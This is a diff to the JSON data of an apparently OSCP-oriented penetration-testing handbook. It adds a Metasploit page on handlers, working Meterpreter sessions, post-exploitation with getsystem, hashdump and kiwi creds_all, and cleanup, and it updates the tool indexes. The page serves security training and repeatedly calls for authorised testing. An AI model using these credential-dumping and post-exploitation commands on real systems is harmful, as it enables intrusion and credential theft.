+        "lookFor": "a handler listening before the payload runs, and a session once it does. Staged payloads fetch the second stage; stageless (`_shell`/`_meterpreter` with `reverse_tcp` vs `reverse_https`) trade size for reliability.",
+        "decision": "the handler catches → Step 05. No callback → check the listener address, the target egress path, and whether the payload architecture matches the host.",
+        "next": "Step 05.",
+        "mistake": "starting the handler after the exploit, or letting a firewall block the chosen port. Start the listener first and pick an allowed egress port.",
+        "evidence": "the payload, the handler options, the listener, and the session."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "metasploit",
+       "tags": [
+        "metasploit"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "metasploit-use-the-session",
+     "title": "Use the session",
+     "rawTitle": "Use the session",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "metasploit-05",
+       "n": "05",
+       "title": "Work the session",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "sessions -l\nsessions -i 1\nsysinfo\ngetuid\nshell\nbackground"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the session user, the OS build, and an interactive shell. `background` returns to the console without killing the session.",
+        "decision": "low privilege → Step 06 and local enumeration. Already SYSTEM/root → capture proof and move to credentials and pivoting.",
+        "next": "Step 06.",
+        "mistake": "running `shell` and then closing the terminal. Use `background` to keep the session alive while you work.",
+        "evidence": "`sysinfo`, `getuid`, and the session id."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "metasploit",
+       "tags": [
+        "metasploit"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "metasploit-06",
+       "n": "06",
+       "title": "Post-exploitation and loot",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "getsystem\nhashdump\nrun post/windows/gather/checkvm\nrun post/windows/gather/enum_applications\nrun post/multi/recon/local_exploit_suggester\nloot\nscreenshots"
+        },
+        {
+         "lang": "text",
+         "code": "load kiwi\ncreds_all"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "an established session. Credential dumping is noisy and changes the target; authorised testing only.",
+        "lookFor": "hashes, application versions, missing patches, and a privilege path the suggester proposes. Treat every result as a lead to verify, not a guaranteed escalation.",
+        "decision": "hashes obtained → crack or pass them. A local exploit suggested → validate it manually before running. No path → fall back to the manual privilege-escalation page.",
+        "next": "the matching privesc or credential page, or Step 07 to record it.",
+        "mistake": "firing `getsystem` and assuming SYSTEM on every build. It depends on the token and the module; confirm with `getuid`.",
+        "evidence": "the dumped hashes (redacted), the module output, and the resulting privilege level."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "metasploit",
+       "tags": [
+        "metasploit"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "metasploit-07",
+       "n": "07",
+       "title": "Record, then clean up",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "db_status\nworkspace -a <ENGAGEMENT>\ndb_nmap -sV -p- <TARGET_IP>\nhosts\nservices\nvulns\nloot\nnotes -a \"EternalBlue session as NT AUTHORITY\\\\SYSTEM\"\nsessions -k\nexit"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "hosts, services and loot stored against one workspace, and a notes line that turns the session into a reportable finding.",
+        "decision": "the engagement is recorded → export the workspace (`db_export -f xml`) and write the finding. Finished with the target → kill the session and remove uploaded payloads.",
+        "next": "reporting.",
+        "mistake": "leaving the database empty and relying on scrollback. Start a workspace before the first scan so every result is attached to the engagement.",
+        "evidence": "the workspace name, `db_export`, the notes, and the cleanup commands."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "metasploit",
+       "tags": [
+        "metasploit"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "metasploit-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "Search returns many modules",
+         "Filter by platform/CVE/rank (Step 01)",
+         "Run the first result"
+        ],
+        [
+         "`check` says safe",
+         "Verify the version another way",
+         "Fire anyway"
+        ],
+        [
+         "No session after `run`",
+         "Read output, fix `LHOST`/target",
+         "Re-run blindly"
+        ],
+        [
+         "Session is low privilege",
+         "Local enumeration + suggester (Step 06)",
+         "Assume `getsystem` works"
+        ],
+        [
+         "Hashes dumped",
+         "Crack or pass them",
+         "Paste them unredacted"
+        ],
+        [
+         "Exam target",
+         "Check the current Metasploit allowance",
+         "Use it on every machine"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "metasploit-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`no session created`",
+         "Wrong target/build or unreachable `LHOST`",
+         "Re-check version and routing"
+        ],
+        [
+         "Handler never receives",
+         "Listener started after the payload",
+         "Start handler first"
+        ],
+        [
+         "Session dies immediately",
+         "Payload architecture mismatch",
+         "Match x86/x64"
+        ],
+        [
+         "`getsystem` does nothing",
+         "Token/module unsupported",
+         "Use the suggester or manual privesc"
+        ],
+        [
+         "`db_nmap` fails",
+         "Database not initialised",
+         "`msfdb init`, then `db_status`"
+        ],
+        [
+         "Module not found",
+         "Outdated framework",
+         "`apt update && apt install metasploit-framework`"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "metasploit-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The search query and module path, with the CVE and affected version.",
+        "The full options table and `check` output.",
+        "The payload, handler, and session id.",
+        "`sysinfo`, `getuid`, and the privilege level reached.",
+        "Stored loot, workspace export, and the cleanup commands."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "metasploit-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`msfconsole -h`, `msfvenom -h`.",
+        "Metasploit documentation:",
+        "Metasploit Unleashed:",
+        "OSCP exam guide:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "metasploit-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `msfconsole` and `msfvenom`. No target was contacted, so every step is **Documented**. Module availability, target compatibility and `check` behaviour are environment dependent; Steps 03, 04 and 06 are **Advanced** and change the target. The OSCP guide restricts Metasploit/Meterpreter use to a limited number of exam machines — confirm the current rule for your sitting before relying on it."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 7,
+   "commandCount": 9
   },
   {
    "id": "4011e51238b58122ac9bc9c86520d03e",
@@ -32474,7 +33675,7 @@
         [
          "Documented",
          "Standard technique from the source handbook; not executed and not checked against an installed tool.",
-         "331"
+         "351"
         ]
        ]
       },
@@ -32817,7 +34018,7 @@
          "Kali / Linux",
          "user; admin on the target for Pwn3d!",
          "Checked on 1.5.1. CrackMapExec (cme) is deprecated but still installs and takes the same arguments; prefer nxc.",
-         "SMB, NFS, SNMP, WinRM, POP3 & IMAP, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Windows Privilege Escalation, Passwords & Hashes, Tunneling & Pivoting"
+         "SMB, NFS, SNMP, WinRM, POP3 & IMAP, Login Brute Forcing, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Windows Privilege Escalation, Passwords & Hashes, Tunneling & Pivoting"
         ],
         [
          "**rpcclient**",
@@ -33021,7 +34222,7 @@
          "Kali / Linux",
          "user",
          "No default timeout: add --max-time on anything that can hang. -I is HEAD and behaves differently from a GET.",
-         "Troubleshooting, Directory & Virtual Host Enumeration, FTP, WinRM, Debug Ports, POP3 & IMAP, Oracle TNS, HTTP & HTTPS, SQL Injection, Cross-Site Scripting, File Inclusion, Command Injection, File Upload, IDOR, XXE, Common Web Applications, Security Filters & HTTP Verb Tampering, Shells & File Transfer, Tunneling & Pivoting"
+         "Troubleshooting, Directory & Virtual Host Enumeration, FTP, WinRM, Debug Ports, POP3 & IMAP, Oracle TNS, HTTP & HTTPS, SQL Injection, Cross-Site Scripting, File Inclusion, Command Injection, File Upload, IDOR, XXE, Common Web Applications, Security Filters & HTTP Verb Tampering, Login Brute Forcing, Web Proxies, Shells & File Transfer, Tunneling & Pivoting"
         ],
         [
          "**feroxbuster**",
@@ -33039,7 +34240,7 @@
          "Kali / Linux",
          "user",
          "Checked on 2.1.0-dev. -s hides connection errors and exits 0 with no hits, so do not use it blind.",
-         "Directory & Virtual Host Enumeration, HTTP & HTTPS, File Upload, IDOR"
+         "Directory & Virtual Host Enumeration, HTTP & HTTPS, File Upload, IDOR, Web Proxies"
         ],
         [
          "**Gobuster**",
@@ -33084,7 +34285,7 @@
          "Kali / Linux",
          "user",
          "Checked on 3.6.3. s_client needs </dev/null and -servername for SNI; without the redirect the pipe to x509 hangs.",
-         "SMTP, POP3 & IMAP, HTTP & HTTPS, Linux Privilege Escalation"
+         "SMTP, POP3 & IMAP, HTTP & HTTPS, Web Proxies, Linux Privilege Escalation"
         ],
         [
          "**sqlmap**",
@@ -33093,7 +34294,7 @@
          "Kali / Linux",
          "user",
          "Automates injection detection and dumping. Prefer manual proof first; --batch stops interactive prompts, and --os-shell changes target state.",
-         "SQL Injection"
+         "SQL Injection, Web Proxies"
         ],
         [
          "**sslscan**",
@@ -33204,7 +34405,7 @@
          "Kali / Linux",
          "user",
          "Rate limits and account lockout are real; check the password policy before spraying.",
-         "Databases, RDP, POP3 & IMAP, VNC & X11, Passwords & Hashes"
+         "Databases, RDP, POP3 & IMAP, VNC & X11, Login Brute Forcing, Passwords & Hashes"
         ],
         [
          "**Inveigh**",
@@ -33414,7 +34615,7 @@
          "Kali / Linux",
          "user",
          "First start initialises the database and can take minutes. The exam rules restrict mass scanners and Metasploit modules — read them first.",
-         "RDP, IPMI, Common Web Applications, Exploit Research & Payload Handling, Bleeding Edge Vulnerabilities, Windows Privilege Escalation, Tunneling & Pivoting"
+         "RDP, IPMI, Common Web Applications, Exploit Research & Payload Handling, Metasploit Framework, Bleeding Edge Vulnerabilities, Windows Privilege Escalation, Tunneling & Pivoting"
         ],
         [
          "**msfvenom**",
@@ -33423,7 +34624,7 @@
          "Kali / Linux",
          "user",
          "Payload and encoder names change between releases (x64/x86 sha1 encoders are gone); msfvenom -l payloads is authoritative.",
-         "Common Web Applications, Exploit Research & Payload Handling, Bleeding Edge Vulnerabilities"
+         "Common Web Applications, Exploit Research & Payload Handling, Metasploit Framework, Bleeding Edge Vulnerabilities"
         ],
         [
          "**Ncat**",
@@ -33531,7 +34732,7 @@
          "Kali / Linux",
          "user",
          "Local copy of Exploit-DB; searchsploit -u updates it. Paths in old exploits are usually wrong for your target.",
-         "FTP, SMTP, Common Web Applications, Exploit Research & Payload Handling, Linux Privilege Escalation, Windows Privilege Escalation"
+         "FTP, SMTP, Common Web Applications, Exploit Research & Payload Handling, Metasploit Framework, Linux Privilege Escalation, Windows Privilege Escalation"
         ],
         [
          "**socat**",
@@ -33549,7 +34750,7 @@
          "Kali / Linux",
          "user",
          "Flags checked against the build host; -p needs privileges to see every process.",
-         "Troubleshooting, Debug Ports, Linux Privilege Escalation, Tunneling & Pivoting"
+         "Troubleshooting, Debug Ports, Web Proxies, Linux Privilege Escalation, Tunneling & Pivoting"
         ],
         [
          "**ssh-keygen**",
@@ -33567,7 +34768,7 @@
          "Kali / Linux",
          "user",
          "Not installed on the audit host and not part of a minimal Debian install. For one known credential, not a wordlist loop.",
-         "SSH"
+         "SSH, Login Brute Forcing"
         ],
         [
          "**sshuttle**",
@@ -34078,6 +35279,18 @@
    "label": "Filter Bypass"
   },
   {
+   "id": "bruteforce",
+   "label": "Login Brute Force"
+  },
+  {
+   "id": "proxy",
+   "label": "Web Proxy"
+  },
+  {
+   "id": "metasploit",
+   "label": "Metasploit"
+  },
+  {
    "id": "impacket",
    "label": "Impacket"
   },
@@ -34183,9 +35396,9 @@
    "icon": "🕸️",
    "order": 40,
    "description": "The web surface in the order you meet it: directories, logins, injection, file handling and the app that is already installed.",
-   "pageCount": 10,
-   "stepCount": 80,
-   "commandCount": 86
+   "pageCount": 12,
+   "stepCount": 93,
+   "commandCount": 99
   },
   {
    "id": "exploitation",
@@ -34193,9 +35406,9 @@
    "icon": "💥",
    "order": 50,
    "description": "Turn a vulnerability into a shell: research, frameworks, payloads and getting files onto the target.",
-   "pageCount": 2,
-   "stepCount": 29,
-   "commandCount": 31
+   "pageCount": 3,
+   "stepCount": 36,
+   "commandCount": 40
   },
   {
    "id": "ad",
